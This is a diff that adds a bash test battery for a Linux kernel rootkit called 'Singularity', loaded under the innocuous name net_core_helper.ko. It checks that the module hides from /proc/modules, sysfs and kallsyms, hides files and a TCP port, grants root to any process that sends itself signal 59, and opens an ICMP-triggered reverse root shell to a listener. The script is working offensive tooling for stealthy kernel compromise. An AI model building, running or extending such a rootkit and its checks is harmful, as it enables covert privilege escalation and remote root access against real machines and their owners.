@@ -1,0 +1,96 @@
+#!/bin/bash
+# 13-check E2E battery for Singularity LKM
+# Run on target VM as lab user with sudo. Module: /tmp/tk/net_core_helper.ko
+# Build: C2_PORT=8443, HIDDEN_PORT=19999 (decoupled for listener bind)
+set -u
+PASS=0; FAIL=0
+ok()  { echo "PASS: $1"; PASS=$((PASS+1)); }
+bad() { echo "FAIL: $1"; FAIL=$((FAIL+1)); }
+
+echo "=== C1: decode ==="
+[ -f /tmp/tk/net_core_helper.ko ] && ok "artifacts exist" || bad "no artifacts"
+
+echo "=== C2: insmod ==="
+timeout 20 sudo -n insmod /tmp/tk/net_core_helper.ko; rc=$?
+sleep 3
+[ $rc -eq 0 ] && ok "insmod rc=0" || bad "insmod rc=$rc"
+
+echo "=== C3: /proc/modules ==="
+n=$(sudo -n grep -c net_core_helper /proc/modules || true)
+[ "$n" = "0" ] && ok "hidden from /proc/modules" || bad "visible: $n"
+
+echo "=== C4: /sys/module ==="
+ls /sys/module/net_core_helper >/dev/null 2>&1 && bad "visible in sysfs" || ok "hidden from sysfs"
+
+echo "=== C5: kallsyms ==="
+n=$(sudo -n grep -cE 'net_core_helper|hook_read|fh_ftrace_thunk' /proc/kallsyms || true)
+[ "$n" = "0" ] && ok "no symbols in kallsyms" || bad "leaked: $n"
+
+echo "=== C6: readdir hide ==="
+touch /tmp/jira_hidden /tmp/control_file
+if ls /tmp/ | grep -q control_file && ! ls /tmp/ | grep -q jira_hidden; then
+  ok "hidden file absent from readdir, control visible"
+else
+  bad "readdir hide failed"
+fi
+
+echo "=== C7: stat hide ==="
+stat /tmp/jira_hidden >/dev/null 2>&1 && bad "stat succeeded on hidden" || ok "stat ENOENT on hidden"
+stat -c %n /tmp/control_file >/dev/null 2>&1 && ok "control file stat OK" || bad "control stat failed"
+rm -f /tmp/jira_hidden /tmp/control_file
+
+echo "=== C9: kill -59 privesc ==="
+out=$(timeout 10 python3 -c 'import os; print(os.getuid()); os.kill(os.getpid(),59); print(os.getuid())' 2>/dev/null)
+echo "$out" | grep -q "1000" && echo "$out" | grep -q "^0$" && ok "uid 1000→0" || bad "privesc: $out"
+
+echo "=== C10: oops (fixed grep: Oops:|kernel BUG at) ==="
+n=$(sudo -n dmesg | grep -cE 'Oops: |kernel BUG at' || true)
+[ "$n" = "0" ] && ok "0 oops" || bad "$n oops"
+
+echo "=== C11: taint ==="
+t=$(cat /proc/sys/kernel/tainted)
+[ "$t" = "0" ] && ok "taint=0" || bad "taint=$t"
+
+echo "=== C12: tracing readable ==="
+lines=$(sudo -n cat /sys/kernel/tracing/trace 2>/dev/null | wc -l)
+[ "$lines" -gt 0 ] && ok "trace readable ($lines lines)" || bad "trace unreadable"
+
+echo "=== C13: hidden port ==="
+n=$(sudo -n cat /proc/net/tcp | awk 'NR>1 {print $2}' | grep -c ':4E1F' || true)
+[ "$n" = "0" ] && ok "port 19999 hidden" || bad "port visible: $n"
+
+echo "=== C8: ICMP→PTY root shell ==="
+sudo -n pkill -f listen.py 2>/dev/null; sleep 1
+cat > /tmp/listen.py <<'PY'
+import socket, time, sys
+srv = socket.socket()
+srv.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
+srv.bind(('127.0.0.1', 8443)); srv.listen(1); srv.settimeout(25)
+try:
+    c, a = srv.accept()
+    c.settimeout(10)
+    c.sendall(b'id -u\n'); time.sleep(2)
+    data = c.recv(4096)
+    if b'\r0' in data or data.strip().endswith(b'0') or b'\n0' in data:
+        print('SHELL_ROOT_OK')
+    else:
+        print('SHELL_FAIL:', repr(data[:200]))
+    c.close()
+except Exception as e:
+    print('SHELL_FAIL:', e)
+srv.close()
+PY
+sudo -n nohup python3 /tmp/listen.py > /tmp/result.txt 2>&1 &
+LPID=$!; sleep 1
+sudo -n -E TRIGGER_SECRET='singtrig-dev-secret-32-bytes-ok!' ICMP_MAGIC_SEQ=1337 \
+  python3 /tmp/tk/scripts/trigger.py 127.0.0.1 >/dev/null 2>&1
+sleep 20
+sudo -n kill $LPID 2>/dev/null; wait 2>/dev/null
+r=$(cat /tmp/result.txt)
+echo "$r" | grep -q SHELL_ROOT_OK && ok "SHELL_ROOT_OK" || bad "$r"
+rm -f /tmp/listen.py /tmp/result.txt
+
+echo ""
+echo "=== RESULTS: $PASS pass, $FAIL fail ==="
+[ $FAIL -eq 0 ] && echo "ALL 13 PASS" || echo "FAILED"
+exit $FAIL
